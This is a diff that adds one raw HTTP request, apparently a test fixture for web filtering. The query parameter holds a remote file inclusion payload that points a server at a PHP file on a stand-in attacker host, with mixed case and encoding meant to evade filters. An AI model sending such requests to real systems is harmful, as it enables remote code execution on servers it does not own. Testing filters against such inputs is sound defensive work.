@@ -1,0 +1,4 @@
+GET /a?file=iNcLuDe%3DHtTpS://eViL.tLd/X.pHp HTTP/1.1
+Host: demo.example.com
+Connection: close
+
